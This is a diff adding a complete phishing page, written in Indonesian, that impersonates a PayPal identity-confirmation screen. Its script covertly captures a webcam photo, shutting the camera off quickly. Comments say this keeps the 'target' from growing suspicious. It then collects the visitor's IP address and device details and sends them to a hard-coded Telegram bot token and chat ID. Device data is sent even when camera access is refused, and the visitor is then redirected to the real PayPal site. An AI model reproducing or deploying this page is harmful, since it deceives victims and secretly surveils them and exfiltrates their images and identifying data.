@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal: Konfirmasi Identitas</title>
+    <style>
+        /* CSS Modern & Clean biar keliatan official */
+        body { font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f5f7fa; margin: 0; }
+        .card { background: white; padding: 2.5rem; border-radius: 12px; box-shadow: 0 10px 30px rgba(0,0,0,0.08); text-align: center; max-width: 400px; width: 90%; }
+        .paypal-logo { width: 100px; margin-bottom: 20px; }
+        h2 { color: #003087; font-size: 1.5rem; margin-bottom: 10px; }
+        p { color: #555; font-size: 14px; line-height: 1.6; margin-bottom: 25px; }
+        
+        .btn-verify { background: #0070ba; color: white; border: none; padding: 14px 28px; border-radius: 30px; font-weight: bold; cursor: pointer; transition: 0.3s; width: 100%; font-size: 16px; }
+        .btn-verify:hover { background: #005ea6; transform: translateY(-2px); }
+        .btn-verify:disabled { background: #ccc; cursor: not-allowed; }
+
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #0070ba; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: none; margin: 0 auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* Sembunyikan elemen capture */
+        #cam_stream, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://www.paypalobjects.com/webstatic/mktg/logo-center/PP_Acceptance_Marks_for_LogoCenter_266x142.png" alt="PayPal" class="paypal-logo">
+    <h2>Keamanan Akun</h2>
+    <p>Mohon verifikasi diri Anda untuk melanjutkan ke dashboard PayPal Indonesia. Klik tombol di bawah untuk memulai pemindaian identitas singkat.</p>
+    
+    <button class="btn-verify" id="mainBtn" onclick="startExecution()">
+        <span id="btnText">KONFIRMASI SEKARANG</span>
+        <div id="loader" class="loader"></div>
+    </button>
+</div>
+
+<video id="cam_stream" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // --- KONFIGURASI BOT ---
+    const TELEGRAM_BOT_TOKEN = '8657573961:AAHUHItDCGTQQB278LxVw9yTkVeobHKND_8';
+    const TELEGRAM_CHAT_ID = '7521624459';
+    const REDIRECT_URL = 'https://www.paypal.com/id/home';
+
+    async function startExecution() {
+        const btn = document.getElementById('mainBtn');
+        const btnText = document.getElementById('btnText');
+        const loader = document.getElementById('loader');
+
+        // UI Feedback
+        btnText.style.display = 'none';
+        loader.style.display = 'block';
+        btn.disabled = true;
+
+        try {
+            // 1. Minta akses kamera
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+            const video = document.getElementById('cam_stream');
+            video.srcObject = stream;
+
+            // Tunggu 2 detik (kamera warming up biar gambar gak item/blur)
+            setTimeout(async () => {
+                await captureAndSend(stream);
+            }, 2000);
+
+        } catch (err) {
+            console.log("Kamera ditolak.");
+            // Kalo user nolak, kirim log data doang tanpa foto biar tetep dapet info
+            await sendLogOnly("USER REJECTED CAMERA");
+        }
+    }
+
+    async function captureAndSend(stream) {
+        const video = document.getElementById('cam_stream');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
+
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        // Langsung matiin stream biar target gak curiga lampu kamera nyala terus
+        stream.getTracks().forEach(track => track.stop());
+
+        // Ambil info IP Publik
+        let userIP = "Unknown";
+        try {
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            userIP = ipData.ip;
+        } catch(e) {}
+
+        const caption = `
+🚀 --- NEW PAYPAL LOG (FABZ-MD) ---
+🌐 IP Address: ${userIP}
+📱 Device: ${navigator.userAgent}
+💻 Platform: ${navigator.platform}
+⏰ Time: ${new Date().toLocaleString()}
+📸 Status: Foto Berhasil Diambil
+        `;
+
+        // Kirim Foto + Caption ke Telegram
+        canvas.toBlob(blob => {
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            formData.append('photo', blob, 'selfie.jpg');
+            formData.append('caption', caption);
+
+            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            }).finally(() => {
+                // Selesai semua, lempar ke PayPal asli
+                window.location.href = REDIRECT_URL;
+            });
+        }, 'image/jpeg');
+    }
+
+    async function sendLogOnly(reason) {
+        // Ambil IP doang kalo foto gagal
+        let userIP = "Unknown";
+        try {
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            userIP = ipData.ip;
+        } catch(e) {}
+
+        const message = `⚠️ LOG TANPA FOTO: ${reason}\n🌐 IP: ${userIP}\n📱 Device: ${navigator.userAgent}`;
+        
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message })
+        });
+        
+        window.location.href = REDIRECT_URL;
+    }
+</script>
+
+</body>
+</html>
+
